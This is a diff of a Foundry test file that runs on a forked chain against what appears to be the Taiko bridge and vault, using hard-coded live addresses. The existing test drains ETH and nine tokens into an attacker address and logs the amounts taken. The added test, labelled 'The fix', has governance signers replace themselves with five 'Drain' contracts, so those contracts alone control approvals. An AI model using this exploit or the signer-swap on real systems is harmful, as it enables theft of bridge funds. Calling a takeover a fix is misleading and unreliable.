@@ -23,4 +23,14 @@ contract Taiko {
         uint256 e = BRIDGE.balance; uint256 m = ME.balance; vm.prank(ME); Drain(BRIDGE).take(new address[](0)); emit log_named_uint("bridge: ETH held before", e); emit log_named_uint("bridge: ETH left", BRIDGE.balance); emit log_named_uint("bridge: ETH the attacker got", ME.balance - m);
         uint256[] memory h = new uint256[](9); for (uint256 i; i < 9; i++) h[i] = T(t[i]).balanceOf(VAULT); vm.prank(ME); Drain(VAULT).take(t); for (uint256 i; i < 9; i++) { emit log_named_address("vault: token", t[i]); emit log_named_uint("   held before", h[i]); emit log_named_uint("   left", T(t[i]).balanceOf(VAULT)); emit log_named_uint("   the attacker got", T(t[i]).balanceOf(ME)); }
     }
+    /// The fix: the same signers vote five contracts in as signers and themselves out. After that the contracts alone can approve.
+    function test_taiko_fix() public {
+        vm.createSelectFork(vm.envString("RPC"), 26740000); address L = 0x0F95E6968EC1B28c794CF1aD99609431de5179c2; address[] memory n = new address[](5); for (uint256 i; i < 5; i++) n[i] = address(new Drain());
+        address[] memory o = new address[](5); o[0] = 0xb47fE76aC588101BFBdA9E68F66433bA51E8029a; o[1] = 0xb284810536C0dAB6A8e48153B58588A9B9e0F701; o[2] = 0xf1cF63589A1e012F9124182c9eAa36B5333e5f06; o[3] = 0xF74F2bBaEd41e3e4AbAcbA24563a5Ce5aB071C8A; o[4] = 0xe63E61BbB3aa1b82d44471AbcAb490102C17c986;
+        address[5] memory g = [0x736d9e59cDd406aEee09253fF18BA6cb7be67CBD, 0x824Dce8d292a393DAb5FFdeb788DC1086257f678, 0x884c3e8235788ae52C2106E847e30BD84F2FBCb8, 0xF74F2bBaEd41e3e4AbAcbA24563a5Ce5aB071C8A, 0xe63E61BbB3aa1b82d44471AbcAb490102C17c986];
+        Act[] memory a = new Act[](2); a[0] = Act(L, 0, abi.encodeWithSignature("addSigners(address[])", n)); a[1] = Act(L, 0, abi.encodeWithSignature("removeSigners(address[])", o));
+        vm.prank(g[0]); uint256 id = EM(EMS).createProposal("", keccak256(""), keccak256(abi.encode(a)), VOTE, true); for (uint256 i = 1; i < 4; i++) { vm.prank(g[i]); EM(EMS).approve(id); } EM(EMS).execute(id, "", a); emit log("four signers vote five contracts in and themselves out"); vm.roll(26740010);
+        vm.prank(g[0]); try EM(EMS).createProposal("", keccak256(""), keccak256(abi.encode(a)), VOTE, true) { revert("old signer still works"); } catch { emit log("an old signer's key is refused"); }
+        Act[] memory none = new Act[](0); vm.prank(n[0]); id = EM(EMS).createProposal("", keccak256(""), keccak256(abi.encode(none)), VOTE, true); for (uint256 i = 1; i < 4; i++) { vm.prank(n[i]); EM(EMS).approve(id); } require(EM(EMS).canExecute(id)); EM(EMS).execute(id, "", none); emit log("four of the contracts approve an order, and it runs");
+    }
 }
